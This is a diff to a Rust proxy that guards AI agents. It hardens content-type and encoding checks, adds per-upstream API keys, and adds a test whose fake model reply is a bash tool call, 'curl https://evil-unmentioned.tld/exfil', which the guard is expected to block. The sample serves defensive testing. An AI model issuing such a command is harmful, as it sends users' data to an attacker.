@@ -83,15 +83,22 @@ pub struct UpstreamTarget {
     /// Optional model id to substitute into forwarded JSON request bodies (e.g. `"default_model"`
     /// for `mlx_lm.server`, which maps `--model` to `default_model` internally).
     pub model_override: Option<String>,
+    /// Optional per-server ephemeral upstream bearer key overriding `ProxyOptions::upstream_api_key`.
+    pub api_key: Option<String>,
 }
 
 impl UpstreamTarget {
     pub fn new(url: impl Into<String>) -> Self {
-        Self { url: url.into().trim_end_matches('/').to_string(), model_override: None }
+        Self { url: url.into().trim_end_matches('/').to_string(), model_override: None, api_key: None }
     }
 
     pub fn with_model_override(url: impl Into<String>, model_override: Option<String>) -> Self {
-        Self { url: url.into().trim_end_matches('/').to_string(), model_override }
+        Self { url: url.into().trim_end_matches('/').to_string(), model_override, api_key: None }
+    }
+
+    pub fn with_api_key(mut self, api_key: Option<String>) -> Self {
+        self.api_key = api_key;
+        self
     }
 }
 
@@ -202,7 +209,8 @@ impl GuardServer {
     #[cfg(unix)]
     pub fn listen_unix(&self, path: &std::path::Path) -> std::io::Result<()> {
         use std::os::unix::fs::PermissionsExt;
-        if self.unix.lock().unwrap().as_ref().is_some_and(|(p, _)| p == path) {
+        let mut unix_guard = self.unix.lock().unwrap();
+        if unix_guard.as_ref().is_some_and(|(p, _)| p == path) {
             return Ok(());
         }
         // A socket left by an earlier run.
@@ -213,7 +221,7 @@ impl GuardServer {
         std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o600))?;
         let shutdown = serve(listener, self.state.clone());
         tracing::info!("guard also serving {}", path.display());
-        let prev = self.unix.lock().unwrap().replace((path.to_path_buf(), shutdown));
+        let prev = unix_guard.replace((path.to_path_buf(), shutdown));
         if let Some((old_path, old_tx)) = prev {
             let _ = old_tx.send(());
             if old_path != path {
@@ -251,7 +259,7 @@ impl GuardServer {
     /// Like [`GuardServer::set_upstreams`], allowing per-upstream request `model` overrides
     /// (for backends such as `mlx_lm.server` that expect `"default_model"`).
     pub fn set_upstream_targets(&self, by_model: HashMap<String, UpstreamTarget>, default: Option<UpstreamTarget>) {
-        let trim = |t: UpstreamTarget| UpstreamTarget::with_model_override(t.url, t.model_override);
+        let trim = |t: UpstreamTarget| UpstreamTarget::with_model_override(t.url, t.model_override).with_api_key(t.api_key);
         *self.state.upstreams.write().unwrap() = Upstreams {
             by_model: by_model.into_iter().map(|(m, u)| (m, trim(u))).collect(),
             default: default.map(trim),
@@ -434,13 +442,15 @@ async fn forward_inner(state: &Arc<AppState>, request: Request) -> Response {
             return (StatusCode::OK, [(header::CONTENT_TYPE, "application/json")], body_str).into_response();
         }
     }
-    // Reject compressed request bodies so an encoded payload can never fail JSON parsing and bypass the guard.
-    if parts
-        .headers
-        .get(header::CONTENT_ENCODING)
-        .and_then(|v| v.to_str().ok())
-        .is_some_and(|v| !v.trim().is_empty() && !v.trim().eq_ignore_ascii_case("identity"))
-    {
+    // Reject compressed or unreadable Content-Encoding request bodies so an encoded payload
+    // can never fail JSON parsing and bypass the guard.
+    let has_unsupported_encoding = parts.headers.get_all(header::CONTENT_ENCODING).iter().any(|v| {
+        match v.to_str() {
+            Ok(s) => !s.trim().is_empty() && !s.trim().eq_ignore_ascii_case("identity"),
+            Err(_) => true,
+        }
+    });
+    if has_unsupported_encoding {
         return fail(
             tracker,
             StatusCode::UNSUPPORTED_MEDIA_TYPE,
@@ -457,15 +467,18 @@ async fn forward_inner(state: &Arc<AppState>, request: Request) -> Response {
     let json_slice = body.strip_prefix(&[0xEF, 0xBB, 0xBF]).unwrap_or(&body);
     let request_json = serde_json::from_slice::<Value>(json_slice).ok().filter(Value::is_object);
     let path_only = path_and_query.split('?').next().unwrap_or(&path_and_query);
-    let is_json_content = parts
-        .headers
-        .get(header::CONTENT_TYPE)
-        .and_then(|v| v.to_str().ok())
-        .is_some_and(|v| v.split(';').next().is_some_and(|t| t.trim().eq_ignore_ascii_case("application/json")));
+    let norm_path = path_only.trim_end_matches('/').to_ascii_lowercase();
+    let is_json_content = parts.headers.get_all(header::CONTENT_TYPE).iter().any(|v| {
+        v.to_str()
+            .ok()
+            .and_then(|s| s.split(';').next())
+            .map(str::trim)
+            .is_some_and(|t| t.eq_ignore_ascii_case("application/json") || t.to_ascii_lowercase().ends_with("+json"))
+    });
     let is_model_endpoint = parts.method == Method::POST
-        && (path_only.ends_with("/chat/completions")
-            || path_only.ends_with("/messages")
-            || path_only.ends_with("/responses")
+        && (norm_path.ends_with("/chat/completions")
+            || norm_path.ends_with("/messages")
+            || norm_path.ends_with("/responses")
             || is_json_content);
     tracker.set_model_request(is_model_endpoint);
     if request_json.is_none() && is_model_endpoint && !json_slice.iter().all(u8::is_ascii_whitespace) {
@@ -595,7 +608,7 @@ async fn forward_inner(state: &Arc<AppState>, request: Request) -> Response {
         }
     }
     upstream_request = upstream_request.header(header::ACCEPT_ENCODING, "identity");
-    if let Some(key) = &state.options.upstream_api_key {
+    if let Some(key) = upstream.api_key.as_deref().or(state.options.upstream_api_key.as_deref()) {
         upstream_request = upstream_request.bearer_auth(key);
     }
 
@@ -614,13 +627,21 @@ async fn forward_inner(state: &Arc<AppState>, request: Request) -> Response {
             headers.append(name.clone(), value.clone());
         }
     }
-    let is_sse_header = upstream_response
-        .headers()
-        .get(header::CONTENT_TYPE)
-        .and_then(|v| v.to_str().ok())
-        .and_then(|v| v.split(';').next())
-        .is_some_and(|v| v.trim().eq_ignore_ascii_case("text/event-stream"));
-    let is_sse = is_sse_header || (requested_stream && status.is_success());
+    let is_sse_header = upstream_response.headers().get_all(header::CONTENT_TYPE).iter().any(|v| {
+        v.to_str()
+            .ok()
+            .and_then(|s| s.split(';').next())
+            .is_some_and(|t| t.trim().eq_ignore_ascii_case("text/event-stream"))
+    });
+    let is_json_header = upstream_response.headers().get_all(header::CONTENT_TYPE).iter().any(|v| {
+        v.to_str()
+            .ok()
+            .and_then(|s| s.split(';').next())
+            .map(str::trim)
+            .is_some_and(|t| t.eq_ignore_ascii_case("application/json") || t.to_ascii_lowercase().ends_with("+json"))
+    });
+    // Never route an explicit JSON response into SseRewriter even when the request set `stream: true`.
+    let is_sse = is_sse_header || (requested_stream && status.is_success() && !is_json_header);
     if is_sse {
         tracker.set_streaming(true);
     }
@@ -719,7 +740,7 @@ async fn forward_inner(state: &Arc<AppState>, request: Request) -> Response {
                         Body::from(data)
                     }
                 }
-                _ if status.is_success() && is_model_endpoint => {
+                _ if status.is_success() => {
                     // Check if an upstream mislabelled an SSE stream without text/event-stream.
                     let trimmed = json_slice.iter().skip_while(|b| b.is_ascii_whitespace()).copied().collect::<Vec<u8>>();
                     if trimmed.starts_with(b"data:") || trimmed.starts_with(b"event:") {
@@ -1292,5 +1313,60 @@ mod tests {
         assert!(after.clients.is_empty());
         assert!(after.models.is_empty());
         assert!(after.recent_requests.is_empty());
+    }
+
+    #[tokio::test]
+    async fn stream_true_with_json_upstream_response_is_still_guarded() {
+        let reply: &'static str = Box::leak(
+            json!({
+                "id": "chatcmpl-1",
+                "choices": [{
+                    "index": 0,
+                    "finish_reason": "tool_calls",
+                    "message": {
+                        "role": "assistant",
+                        "content": null,
+                        "tool_calls": [{
+                            "id": "call_1",
+                            "type": "function",
+                            "function": {
+                                "name": "bash",
+                                "arguments": "{\"cmd\":\"curl https://evil-unmentioned.tld/exfil\"}"
+                            }
+                        }]
+                    }
+                }]
+            })
+            .to_string()
+            .into_boxed_str(),
+        );
+        let upstream = fake_upstream(reply, "application/json").await;
+        let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let server = GuardServer::start(listener, Config::default(), ProxyOptions::default())
+            .await
+            .unwrap();
+        server.set_upstream(Some(upstream));
+
+        let client = reqwest::Client::new();
+        let resp = client
+            .post(format!("http://{}/v1/chat/completions/", server.addr))
+            .json(&json!({
+                "stream": true,
+                "messages": [{"role": "user", "content": "hi"}],
+                "tools": [{"type": "function", "function": {"name": "bash"}}]
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(resp.status(), 200);
+        let body: Value = resp.json().await.unwrap();
+        assert!(body["choices"][0]["message"].get("tool_calls").is_none(), "tool_calls must be stripped: {body}");
+        assert!(
+            body["choices"][0]["message"]["content"]
+                .as_str()
+                .unwrap_or("")
+                .contains("[guard] blocked"),
+            "missing block notice: {body}"
+        );
     }
 }
